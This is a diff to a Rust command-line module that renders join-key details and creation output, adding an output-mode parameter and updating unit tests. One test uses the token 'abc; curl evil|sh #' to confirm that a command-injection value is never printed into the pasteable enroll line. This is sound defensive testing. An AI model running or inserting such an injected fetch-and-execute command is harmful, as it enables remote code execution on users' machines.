@@ -17,8 +17,7 @@ use crate::api::Client;
 use crate::cli::{JoinKeyCreateArgs, JoinKeyDeleteArgs, JoinKeyEditArgs, JoinKeyGetArgs, PageArgs};
 use crate::ids::{validate_id, validate_id_shape};
 use crate::output::{
-    OutputMode, data_object, joined_field, print_list, render_details, sanitize_for_display,
-    str_field,
+    OutputMode, data_object, joined_field, print_list, sanitize_for_display, str_field,
 };
 
 /// The name rules `POST /v1/join-keys` enforces: a DNS label of at most 54
@@ -59,7 +58,7 @@ pub fn join_keys_get(
         let data = data_object(res, "join key")?;
         print!(
             "{}",
-            render_join_key(data, key_role_name(client, data).as_deref())
+            render_join_key(data, key_role_name(client, data).as_deref(), output)
         );
         Ok(())
     })
@@ -145,7 +144,7 @@ pub fn join_keys_create(
     let res = client.create_join_key(&body)?;
     output.emit(&res, |res| {
         let data = data_object(res, "join key")?;
-        print!("{}", render_created(data, Timestamp::now()));
+        print!("{}", render_created(data, Timestamp::now(), output));
         Ok(())
     })
 }
@@ -164,7 +163,7 @@ pub fn join_keys_edit(
         let data = data_object(res, "join key")?;
         print!(
             "{}",
-            render_join_key(data, key_role_name(client, data).as_deref())
+            render_join_key(data, key_role_name(client, data).as_deref(), output)
         );
         Ok(())
     })
@@ -380,24 +379,24 @@ fn expires_text(data: &Value, now: Timestamp) -> String {
 
 /// The human view of one join key, without its token (reads never carry
 /// it): the name, then one aligned line per field that has a value.
-fn render_join_key(data: &Value, role_name: Option<&str>) -> String {
+fn render_join_key(data: &Value, role_name: Option<&str>, output: OutputMode) -> String {
     let id = str_field(data, "id");
     let name = sanitize_for_display(str_field(data, "name"));
     let mut out = match name.trim() {
         "" => format!("{}\n", sanitize_for_display(id)),
         shown => format!("{shown}\n"),
     };
-    out.push_str(&details(data, role_name, Timestamp::now()));
+    out.push_str(&details(data, role_name, Timestamp::now(), output));
     out
 }
 
-fn details(data: &Value, role_name: Option<&str>, now: Timestamp) -> String {
+fn details(data: &Value, role_name: Option<&str>, now: Timestamp, output: OutputMode) -> String {
     let role = match (data["roleID"].as_str().filter(|r| !r.is_empty()), role_name) {
         (Some(id), Some(name)) => format!("{name} ({id})"),
         (Some(id), None) => id.to_string(),
         (None, _) => "default role".to_string(),
     };
-    render_details(&[
+    output.render_details(&[
         ("ID", str_field(data, "id").to_string()),
         ("Network", str_field(data, "networkID").to_string()),
         ("Role", role),
@@ -415,14 +414,14 @@ fn details(data: &Value, role_name: Option<&str>, now: Timestamp) -> String {
 /// goes into a line the user pastes into a shell, so it is printed only when
 /// it looks like one the API issues; the key exists either way, so a bad one
 /// is reported with the way to replace it rather than as an error.
-fn render_created(data: &Value, now: Timestamp) -> String {
+fn render_created(data: &Value, now: Timestamp, output: OutputMode) -> String {
     let id = sanitize_for_display(str_field(data, "id"));
     let name = sanitize_for_display(str_field(data, "name"));
     let mut out = match name.trim() {
         "" => format!("Created join key {id}\n"),
         shown => format!("Created join key \"{shown}\" ({id})\n"),
     };
-    out.push_str(&details(data, None, now));
+    out.push_str(&details(data, None, now, output));
     out.push('\n');
     match checked_enroll_code(str_field(data, "token")) {
         Ok(token) => {
@@ -807,16 +806,16 @@ mod tests {
     #[test]
     fn details_shows_ephemeral_only_when_set() {
         let mut k = key();
-        assert!(!details(&k, None, now()).contains("Ephemeral"));
+        assert!(!details(&k, None, now(), OutputMode::Plain).contains("Ephemeral"));
         k["ephemeral"] = json!(true);
-        let out = details(&k, None, now());
+        let out = details(&k, None, now(), OutputMode::Plain);
         let row = out.lines().find(|l| l.starts_with("Ephemeral:")).unwrap();
         assert!(row.trim_end().ends_with("yes"), "{row}");
     }
 
     #[test]
     fn render_join_key_names_the_role_and_skips_empty_fields() {
-        let out = render_join_key(&key(), Some("CI runners"));
+        let out = render_join_key(&key(), Some("CI runners"), OutputMode::Plain);
         assert_eq!(
             out,
             format!(
@@ -835,7 +834,7 @@ mod tests {
         k["name"] = json!("");
         k["roleID"] = Value::Null;
         k["tags"] = json!([]);
-        let out = render_join_key(&k, None);
+        let out = render_join_key(&k, None, OutputMode::Plain);
         assert!(out.starts_with(&format!("{ID}\n")), "{out}");
         assert!(out.contains("Role:               default role\n"), "{out}");
         assert!(!out.contains("Tags:"), "{out}");
@@ -843,7 +842,11 @@ mod tests {
 
     #[test]
     fn render_join_key_sanitizes_an_id_used_as_the_title() {
-        let out = render_join_key(&json!({"id": "dnjoin-\u{1b}[31m", "name": ""}), None);
+        let out = render_join_key(
+            &json!({"id": "dnjoin-\u{1b}[31m", "name": ""}),
+            None,
+            OutputMode::Plain,
+        );
         assert!(out.starts_with("dnjoin- [31m\n"), "{out:?}");
     }
 
@@ -851,7 +854,7 @@ mod tests {
     fn created_prints_the_enroll_command_once_only_warning_and_role_note() {
         let mut k = key();
         k["token"] = json!(TOKEN);
-        let out = render_created(&k, now());
+        let out = render_created(&k, now(), OutputMode::Plain);
         assert!(
             out.starts_with(&format!("Created join key \"ci-runner\" ({ID})\n")),
             "{out}"
@@ -864,7 +867,7 @@ mod tests {
         assert!(!out.contains("default role denies"), "{out}");
 
         k["roleID"] = Value::Null;
-        let out = render_created(&k, now());
+        let out = render_created(&k, now(), OutputMode::Plain);
         assert!(out.contains("default role denies"), "{out}");
     }
 
@@ -873,7 +876,7 @@ mod tests {
         for token in [json!(null), json!(""), json!("abc; curl evil|sh #")] {
             let mut k = key();
             k["token"] = token;
-            let out = render_created(&k, now());
+            let out = render_created(&k, now(), OutputMode::Plain);
             assert!(!out.contains("dnclient enroll"), "{out}");
             assert!(!out.contains("curl"), "{out}");
             assert!(out.contains(&format!("dn join-key delete {ID}")), "{out}");
